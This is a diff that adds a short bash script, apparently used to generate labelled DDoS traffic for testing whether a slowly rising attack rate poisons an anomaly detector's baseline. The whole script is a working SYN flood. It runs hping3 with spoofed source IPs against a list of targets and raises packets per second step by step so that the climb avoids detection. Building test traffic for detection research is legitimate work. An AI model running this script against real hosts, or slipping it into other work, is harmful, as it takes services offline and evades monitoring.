@@ -1,0 +1,34 @@
+#!/bin/bash
+# DDoS label. Raises the attack rate in small steps over a long period, to
+# test whether a slow climb lets the baseline learn the attack as normal
+# traffic. Run against a target that already has a real Normal baseline.
+#
+# Usage: sudo ./poison_ramp [targets_file] [source_ips_file] [steps] [step_s] [start_pps] [step_pps]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+STEPS="${3:-30}"
+STEP_S="${4:-60}"
+START_PPS="${5:-20}"
+STEP_PPS="${6:-10}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+
+for ((step = 0; step < STEPS; step++)); do
+    pps=$(( START_PPS + step * STEP_PPS ))
+    per_source_us=$(( 1000000 * ${#SOURCES[@]} / (pps * ${#TARGETS[@]}) ))
+    [[ "$per_source_us" -lt 1000 ]] && per_source_us=1000
+    PIDS=()
+    for target in "${TARGETS[@]}"; do
+        for src in "${SOURCES[@]}"; do
+            timeout "$STEP_S" hping3 -S -p "${target##*:}" -a "$src" \
+                -i "u${per_source_us}" "${target%%:*}" >/dev/null 2>&1 &
+            PIDS+=($!)
+        done
+    done
+    echo "poison_ramp: step $step, about ${pps} pps per target"
+    wait "${PIDS[@]}" 2>/dev/null || true
+done
+echo "Done."
